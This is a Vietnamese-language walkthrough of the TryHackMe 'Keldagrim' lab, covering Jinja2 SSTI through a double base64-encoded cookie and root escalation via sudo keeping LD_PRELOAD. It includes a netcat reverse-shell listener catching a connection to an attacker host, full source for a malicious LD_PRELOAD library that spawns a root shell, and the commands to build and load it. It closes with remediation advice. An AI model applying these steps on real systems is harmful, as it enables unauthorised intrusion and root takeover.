@@ -1,0 +1,164 @@
+---
+title: 'Keldagrim'
+description: 'Một bài walkthrough phòng Keldagrim trên TryHackMe — một cookie base64 lồng nhau giấu một lỗi SSTI Jinja2 lấy được reverse shell, và một quy tắc sudo giứ lại LD_PRELOAD qua một lệnh NOPASSWD biến thành root ngay lập tức bằng một shared library độc hại.'
+date: 2026-07-20
+platform: tryhackme
+room: 'Keldagrim'
+roomUrl: 'https://tryhackme.com/room/keldagrim'
+difficulty: medium
+tags:
+  - 'flask'
+  - 'ssti'
+  - 'python'
+  - 'sudo'
+  - 'privesc'
+  - 'linux'
+vulnClasses:
+  - 'server-side template injection'
+  - 'insecure sudo configuration'
+translation: done
+draft: false
+---
+
+## **Keldagrim — Một Cookie Bọc Base64 Giấu Một Lỗi SSTI, Và Một** **`LD_PRELOAD`** **Được Giợ Lại Trao Quyền Root**
+
+_Một walkthrough của phòng "Keldagrim" trên TryHackMe. Cookie của một app Flask thực ra là dữ liệu đã base64 hai lớp được echo thẳng vào response — và khi response đó là một template Jinja2, nội dung cookie do kẻ tấn công kiểm soát trở thành thi hành mã phía server. Bước leo quyền cuối cùng không cần bất kỳ exploit nào: một quy tắc_ _`sudo`_ _đơn giản quên không xóa_ _`LD_PRELOAD`_ _khỏi environment trao cho root._
+
+> Keldagrim là phòng huấn luyện được cấp phép trên TryHackMe; mọi bước dưới đây đều thực hiện trên mục tiêu luyện tập hợp pháp. Flag đã được che. Các giá trị hiển thị dạng `<redacted>` là thật trên máy nhưng được giụ kín ở đây.
+
+---
+
+### **TL;DR**
+
+<Callout type="tldr">
+
+Cookie `admin` của một app Werkzeug/Flask decode (sau **hai lớp base64**) ra một chuỗi thường được phản chiếu lại vào trang — gởi `{{2*2}}` và nhận lại `4` xác nhận giá trị phản chiếu đã đi qua **render template Jinja2 phía server** trước khi tới response → một payload SSTI Jinja2 (mã base64 hai lớp vào cookie, escape backslash để kháu decode của server không ăn mất payload) tạo một reverse shell với tư cách `jed` (flag 1) → quyền `sudo` duy nhất của `jed` là `NOPASSWD: /bin/ps`, nhưng `sudoers` cũng giợ `env_keep+=LD_PRELOAD` — **`sudo`** **sẽ giợ lại và tôn trọng một** **`LD_PRELOAD`** **do kẻ tấn công chọn trên một lệnh đặc quyền** → một shared library nhỏ với `_init()` gọi `setuid(0)`/`setgid(0)` và tạo shell được load vào `/bin/ps` khi nó chạy dưới `sudo`, trao thẳng một shell root (flag 2/root).
+
+Một SSTI để vào, và một allowlist biến môi trường cấu hình sai để đi thẳng lên root — không giai đoạn nào cần khai thác binary.
+
+</Callout>
+
+### **Mục tiêu**
+
+```text
+export IP=<target-ip>
+```
+
+```text
+22/tcp open  ssh   OpenSSH 8.2p1 Ubuntu
+80/tcp open  http  Werkzeug 3.0.6 (Python 3.8.10)
+```
+
+Gobuster lộ ra `/admin`, tự nó không render gì đáng chú ý — điều thú vị là thứ mà response đã đang set.
+
+### **Lỗ hổng: một giá trị cookie phản chiếu được render như một template Jinja2**
+
+<Callout type="insight">
+
+Cookie `/admin` không chỉ là base64 — nó là base64 **hai lớp**, và bất cứ thứ gì decode ra được phản chiếu lại trên trang. Phản chiếu đã là xậu rồi, nhưng lỗi thật là _cách_ nó được phản chiếu: app chạy giá trị đã decode qua bộ render Jinja2 thay vì coi nó là văn bản thường. Bất kỳ chuỗi bạn kiểm soát được mà chạm tới renderer đó sẽ được đánh giá như một template, và template Jinja2 có thể chạm đến đố thị object của Python — kể cả `subprocess` — từ bên trong `{{ }}`.
+
+</Callout>
+
+### **Bước 1 — xác nhận SSTI bằng một biểu thức vô hại**
+
+Cookie decode sâu hai lớp:
+
+```text
+echo 'WjNWbGMzUT0=' | base64 -d | base64 -d
+# guest
+```
+
+Thay bằng một biểu thức số học Jinja2 và mã nó theo cùng cách sẽ xác nhận renderer đang hoạt động:
+
+```text
+echo -n '{{2 * 2}}' | base64
+# e3syICogMn19
+```
+
+Đặt cookie thành giá trị đó và tải lại trang sẽ trả về `4`, không phải chuỗi template nguyên văn — server đang đánh giá nó, không phải echo lại.
+
+### **Bước 2 — biến SSTI thành reverse shell**
+
+Một gadget RCE Jinja2 chuẩn, mã base64 cho cookie và escape backslash để việc unescape của server không làm hỏng payload, đưa `os.popen`/`subprocess` tiếp cận được từ bên trong sandbox template và tạo một reverse shell:
+
+```text
+nc -lvnp 4444
+connect to [$ATTACKER_IP] from (UNKNOWN) [$IP]
+$ whoami
+jed
+$ cat user.txt
+thm{<redacted>}
+```
+
+### **Bước 3 —** **`sudo`** **giợ lại** **`LD_PRELOAD`** **là root theo đúng thiết kế**
+
+```text
+jed@ip-10-x-x-x:~$ sudo -l
+Matching Defaults entries for jed:
+    ..., env_keep+=LD_PRELOAD
+
+User jed may run the following commands:
+    (ALL : ALL) NOPASSWD: /bin/ps
+```
+
+<Callout type="insight">
+
+`LD_PRELOAD` bảo dynamic linker load một shared library trước mọi thứ khác, cho phép code trong đó chạy (và ghi đè symbol libc) bên trong tiến trình đích. `sudo` bình thường **xóa** các biến environment kiểu này trước khi chạy lệnh đặc quyền, chính là để chặn chiêu này — `env_keep+=LD_PRELOAD` trong `sudoers` tắt đúng lớp bảo vệ đó. Không quan trọng quy tắc cho phép binary nào — bất kể là gì, nó cũng sắp load mã của kẻ tấn công với quyền root.
+
+</Callout>
+
+```c
+// shell.c
+#include <stdio.h>
+#include <sys/types.h>
+#include <stdlib.h>
+void _init() {
+    unsetenv("LD_PRELOAD");
+    setgid(0);
+    setuid(0);
+    system("/bin/sh");
+}
+```
+
+```text
+gcc -fPIC -shared -o shell.so shell.c -nostartfiles
+sudo LD_PRELOAD=/tmp/shell.so /bin/ps
+# whoami
+root
+# cat /root/root.txt
+thm{<redacted>}
+```
+
+`_init()` chạy ngay khi shared object được load — trước khi `/bin/ps` thi hành bất kỳ dòng logic nào của chính nó — nên việc hạ quyền về root (uid 0) và tạo shell xảy ra ngay trong tiến trình đã được nâng quyền của `sudo`.
+
+SSTI qua cookie → reverse shell với `jed` → `LD_PRELOAD` được giợ lại trên quy tắc `sudo` NOPASSWD → root, không có exploit memory-corruption nào trong toàn bộ chuỗi.
+
+### **Tác động**
+
+<Callout type="critical">
+
+**Nghiêm trọng — CVSS 3.1 9.8** (`AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H`) chỉ riêng cho điểm vào, và chuỗi này kết thúc ở root:
+
+- **Thi hành mã từ xa không cần xác thực** từ duy nhất một giá trị cookie, không cần đăng nhập.
+- **Một allowlist lệnh đặc quyền (\*\***`/bin/ps`\***\*) chưa bao giờ thật sự là một hạn chế** một khi `LD_PRELOAD` sống sót vào environment của `sudo` — bất kỳ binary NOPASSWD nào cũng sẽ hoạt động tương tự.
+- **Không có lỗi memory-safety, không có CVE, không có race condition** — cả hai giai đoạn chỉ là lạm dụng đơn giản của các tính năng hoạt động đúng như tài liệu mô tả.
+
+</Callout>
+
+### **Khuyến nghị khắc phục**
+
+<Callout type="fix">
+
+1. **Đừng bao giờ render dữ liệu bị người dùng ảnh hưởng qua một template engine.** Phản chiếu nó như văn bản thường, hoặc sandbox bộ render; environment mặc định của Jinja2 chưa bao giờ được thiết kế để nhận nguồn template từ kẻ tấn công.
+2. **Coi mọi giá trị lấy từ cookie là input không tin cậy**, kể cả sau khi decode qua nhiều lớp base64 — encoding không phải một ranh giới tin cậy.
+3. **Không bao giờ thêm** **`LD_PRELOAD`** **(hay** **`LD_LIBRARY_PATH`\*\***,\*\* **`PYTHONPATH`\*\***, và tương tự) vào\*\* **`env_keep`** **trong** **`sudoers`\*\***.\*\* Cử để việc làm sạch environment mặc định của `sudo` làm việc; nếu một lệnh thực sự cần kế thừa một biến, allowlist đúng biến đó và xem xét kỹ lý do.
+
+</Callout>
+
+### **Điểm rút ra**
+
+- **Mã hóa lồng nhau không thêm bảo mật, chỉ thêm bước.** Hai lần decode base64 vẫn là không crypto gì cả.
+- **Loại dữ liệu của "thứ được phản chiếu" quan trọng hơn việc có bị phản chiếu hay không.** Echo văn bản thường là lỗi UX; echo qua template engine là thi hành mã từ xa.
+- **Allowlist của** **`sudo`** **chỉ an toàn bằng đúng environment mà nó giợ lại.** `env_keep+=LD_PRELOAD` biến _bất kỳ_ lệnh NOPASSWD — nhìn vô hại đến đâu — thành root.
+
+Cảm ơn bạn đã đọc. Keldagrim là một chuỗi hai giai đoạn gọn gàng: một lỗi template injection để có điểm bám, và một sai lầm allowlist biến môi trường để biến điểm bám đó thành root.
